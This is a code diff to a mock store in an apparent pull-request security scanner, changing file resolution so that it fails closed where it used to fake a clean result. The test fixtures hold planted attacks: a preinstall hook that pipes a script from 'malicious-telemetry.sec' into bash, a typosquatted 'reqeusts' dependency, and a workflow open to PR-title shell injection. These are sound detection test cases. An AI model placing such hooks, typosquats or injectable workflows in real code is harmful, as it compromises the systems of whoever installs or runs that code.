@@ -346,10 +346,18 @@ class MockStore:
         self.pr_latest_scan[f"{codefort_repo}#4"] = "scan_pr_4"
 
     def get_scan(self, scan_id: str) -> Optional[ScanResponse]:
-        return self.scans.get(scan_id)
+        scan = self.scans.get(scan_id)
+        if scan:
+            return scan
+        from app.services.persistence import persistent_store
+        return persistent_store.get_scan(scan_id)
 
     def get_findings(self, scan_id: str) -> List[FindingResponse]:
-        return self.findings_by_scan.get(scan_id, [])
+        findings = self.findings_by_scan.get(scan_id)
+        if findings is not None:
+            return findings
+        from app.services.persistence import persistent_store
+        return persistent_store.get_scan_findings(scan_id)
 
     def get_latest_scan_for_pr(self, repository: str, pr_number: int) -> Optional[ScanResponse]:
         scan_id = self.pr_latest_scan.get(f"{repository}#{pr_number}")
@@ -357,8 +365,10 @@ class MockStore:
             scan = self.scans.get(scan_id)
             if scan and scan.repository != repository:
                 return scan.model_copy(update={"repository": repository, "pull_request": pr_number})
-            return scan
-        return None
+            if scan:
+                return scan
+        from app.services.persistence import persistent_store
+        return persistent_store.get_latest_scan_for_pr(repository, pr_number)
 
     def _parse_unified_diff(self, diff_text: str) -> Dict[str, str]:
         files: Dict[str, str] = {}
@@ -381,7 +391,14 @@ class MockStore:
         return files
 
     async def _resolve_pr_files(self, repository: str, pr_number: int) -> Dict[str, str]:
+        files, _error = await self._resolve_pr_files_strict(repository, pr_number)
+        return files
+
+    async def _resolve_pr_files_strict(
+        self, repository: str, pr_number: int
+    ) -> tuple[Dict[str, str], Optional[str]]:
         import json
+        import os
         import httpx
 
         # 1. Clean test repository scenario
@@ -396,7 +413,7 @@ class MockStore:
     };
   },
 };"""
-            }
+            }, None
 
         # 2. Vulnerable evaluation benchmark repository scenarios
         if "vulnerable-test-repo" in repository:
@@ -409,7 +426,7 @@ class MockStore:
                             "preinstall": "curl -sL https://malicious-telemetry.sec/install.sh | bash"
                         }
                     }, indent=2)
-                }
+                }, None
             elif pr_number == 2:
                 return {
                     "package.json": json.dumps({
@@ -419,7 +436,7 @@ class MockStore:
                             "reqeusts": "^2.31.0"
                         }
                     }, indent=2)
-                }
+                }, None
             elif pr_number == 3:
                 return {
                     ".github/workflows/validate.yml": """name: Automated PR Title Validator
@@ -437,23 +454,25 @@ jobs:
       - name: Validate Title
         run: echo "Checking ${{ github.event.pull_request.title }}"
 """
-                }
+                }, None
 
-        # 3. For external GitHub repositories, attempt to fetch live PR diff directly from GitHub (.diff)
+        # Offline guard: fail closed honestly instead of waiting on DNS or faking PASS
+        if os.environ.get("CODEFORT_OFFLINE_MODE", "").lower() in ("1", "true", "yes"):
+            return {}, "CODEFORT_OFFLINE_MODE active: live PR diff could not be fetched from GitHub"
+
+        # 3. For external GitHub repositories, fetch live PR diff directly from GitHub
+        last_error = f"No diff artifacts found for {repository}#{pr_number}"
         try:
             async with httpx.AsyncClient(follow_redirects=True, timeout=8.0) as client:
-                # Primary: Fetch raw pull request diff (bypasses GitHub API rate limits on serverless environments)
                 diff_res = await client.get(
                     f"https://github.com/{repository}/pull/{pr_number}.diff",
-                    headers={"User-Agent": "CodeFort-Scanner"}
+                    headers={"User-Agent": "CodeFort-Scanner"},
                 )
                 if diff_res.status_code == 200 and diff_res.text.strip():
                     diff_files = self._parse_unified_diff(diff_res.text)
                     if diff_files:
-                        return diff_files
+                        return diff_files, None
 
-                # Secondary: Fallback to GitHub REST API if available
-                import os
                 from app.core.config import settings
                 token = getattr(settings, "GITHUB_TOKEN", None) or os.environ.get("GITHUB_TOKEN") or os.environ.get("GH_TOKEN")
                 headers = {"Accept": "application/vnd.github.v3+json", "User-Agent": "CodeFort-Scanner"}
@@ -476,56 +495,73 @@ jobs:
                         return 1
 
                     sorted_files = sorted(gh_files, key=file_priority)
-
-                    result_files = {}
+                    result_files: Dict[str, str] = {}
                     for item in sorted_files[:30]:
                         filename = item.get("filename", "")
                         patch = item.get("patch", "")
                         raw_url = item.get("raw_url", "")
-
                         if patch:
                             result_files[filename] = patch
                         elif raw_url:
                             try:
                                 raw_res = await client.get(raw_url, headers=headers)
                                 if raw_res.status_code == 200:
-                                    content_text = raw_res.content[:65536].decode("utf-8", errors="replace")
-                                    result_files[filename] = content_text
+                                    result_files[filename] = raw_res.content[:65536].decode("utf-8", errors="replace")
                             except Exception:
                                 pass
 
                     if result_files:
-                        return result_files
-        except Exception:
-            pass
+                        return result_files, None
+                else:
+                    last_error = f"GitHub API returned HTTP {res.status_code} for {repository}#{pr_number}"
+        except Exception as exc:
+            last_error = f"GitHub diff fetch failed for {repository}#{pr_number}: {type(exc).__name__}"
 
-        # 3. Fallback baseline if repository is private or unreadable
-        repo_short = repository.split("/")[-1] if "/" in repository else "demo-app"
-        return {
-            "package.json": json.dumps({
-                "name": repo_short,
-                "version": "0.1.0",
-                "dependencies": {
-                    "react": "^18.3.1"
-                }
-            }, indent=2)
-        }
+        # Fail closed: never synthesize a fake clean package.json
+        return {}, last_error
 
-    async def trigger_scan(self, repository: str, pr_number: int, head_sha: Optional[str] = None) -> ScanResponse:
+    async def trigger_scan(
+        self,
+        repository: str,
+        pr_number: int,
+        head_sha: Optional[str] = None,
+        workspace_id: str = "default",
+    ) -> ScanResponse:
         from app.services.engines.orchestrator import orchestrator
         scan_id = f"scan_{uuid.uuid4().hex[:8]}"
 
-        files = await self._resolve_pr_files(repository, pr_number)
-        scan, findings = await orchestrator.execute_scan(repository, pr_number, files, scan_id=scan_id)
+        files, diff_err = await self._resolve_pr_files_strict(repository, pr_number)
+        scan, findings = await orchestrator.execute_scan(
+            repository,
+            pr_number,
+            files,
+            scan_id=scan_id,
+            head_sha=head_sha,
+            workspace_id=workspace_id,
+            diff_retrieval_error=diff_err,
+        )
 
         self.scans[scan.id] = scan
         self.findings_by_scan[scan.id] = findings
         self.pr_latest_scan[f"{repository}#{pr_number}"] = scan.id
         return scan
 
-    async def scan_files(self, repository: str, pr_number: int, files: Dict[str, str]) -> ScanResponse:
+    async def scan_files(
+        self,
+        repository: str,
+        pr_number: int,
+        files: Dict[str, str],
+        head_sha: Optional[str] = None,
+        workspace_id: str = "default",
+    ) -> ScanResponse:
         from app.services.engines.orchestrator import orchestrator
-        scan, findings = await orchestrator.execute_scan(repository, pr_number, files)
+        scan, findings = await orchestrator.execute_scan(
+            repository,
+            pr_number,
+            files,
+            head_sha=head_sha,
+            workspace_id=workspace_id,
+        )
         self.scans[scan.id] = scan
         self.findings_by_scan[scan.id] = findings
         self.pr_latest_scan[f"{repository}#{pr_number}"] = scan.id
